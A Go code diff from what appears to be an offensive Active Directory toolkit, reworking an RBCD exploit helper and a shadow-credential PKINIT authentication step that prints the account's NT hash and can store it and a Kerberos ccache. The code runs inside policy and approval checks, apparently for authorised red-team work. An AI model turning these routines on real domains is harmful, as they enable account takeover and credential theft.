@@ -31,7 +31,10 @@ type rbcdDirectory interface {
 	ClearRBCD(dn string) error
 }
 
-var s4u2ProxyTicket = kerberos.S4U2ProxyTicket
+var (
+	s4u2ProxyTicket = kerberos.S4U2ProxyTicket
+	pkinitGetTGT    = kerberos.PKINITGetTGT
+)
 
 func runRBCDExploit(client rbcdDirectory, c common, dn string, allowed []string, spn, impersonate, out string, stdout io.Writer) (summary string, artifacts []string, retErr error) {
 	original, err := client.ReadRBCD(dn)
@@ -116,15 +119,14 @@ func runShadowCredAuth(args []string, stdout, stderr io.Writer) int {
 		return cli.ExitUsage
 	}
 	dn, kdc := *target, strings.TrimSpace(c.auth.DC)
-	endpoints := []policy.Endpoint{c.ldapEndpoint()}
+	var endpoints []policy.Endpoint
 	if action == "auth" {
-		var realms map[string]string
+		endpoints = policy.KerberosKDCEndpoints(logicalKDCHost(c.auth, kdc), nil)
+	} else {
+		endpoints = []policy.Endpoint{c.ldapEndpoint()}
 		if c.auth.Kerberos {
-			realms = authRealmKDCs(c.auth)
+			endpoints = append(endpoints, policy.KerberosKDCEndpoints(logicalKDCHost(c.auth, kdc), authRealmKDCs(c.auth))...)
 		}
-		endpoints = append(endpoints, policy.KerberosKDCEndpoints(logicalKDCHost(c.auth, kdc), realms)...)
-	} else if c.auth.Kerberos {
-		endpoints = append(endpoints, policy.KerberosKDCEndpoints(logicalKDCHost(c.auth, kdc), authRealmKDCs(c.auth))...)
 	}
 	return oprun.ExecutePinned(oprun.Spec{
 		Capability:   capability("operate.adops.shadowcred."+action, "Shadow credential "+action, "high", model.MutationWrite),
@@ -140,7 +142,7 @@ func runShadowCredAuth(args []string, stdout, stderr io.Writer) int {
 			if berr != nil {
 				return "", nil, berr
 			}
-			hash, err := kerberos.PKINITGetTGT(kerberos.PKINITOptions{
+			hash, err := pkinitGetTGT(kerberos.PKINITOptions{
 				Username: accountName, Realm: realm, KDC: binding.Home, CertPath: *certPath, KeyPath: *keyPath, OutCCache: c.auth.CCache,
 				KDCCertPath: c.auth.PKINITKDCCert, KDCAnchorPaths: []string(c.auth.PKINITCAs), InsecureSkipKDCVerification: c.auth.PKINITInsecure,
 			})
@@ -148,10 +150,18 @@ func runShadowCredAuth(args []string, stdout, stderr io.Writer) int {
 				return "", nil, err
 			}
 			fmt.Fprintf(stdout, "nt_hash: %s\n", hash)
+			var artifacts []string
 			if c.auth.CCache != "" {
-				return fmt.Sprintf("PKINIT authentication completed for %s", accountName), []string{c.auth.CCache}, nil
+				artifacts = append(artifacts, c.auth.CCache)
 			}
-			return fmt.Sprintf("PKINIT authentication completed for %s", accountName), nil, nil
+			if cli.ActiveGlobal().SaveSecrets {
+				vaultArtifacts, verr := saveShadowCredAuthSecrets(w, hash, c.auth.CCache, stderr)
+				if verr != nil {
+					return "", artifacts, verr
+				}
+				artifacts = append(artifacts, vaultArtifacts...)
+			}
+			return fmt.Sprintf("PKINIT authentication completed for %s", accountName), artifacts, nil
 		}
 
 		client, err := c.connectLDAPPinned(approved)
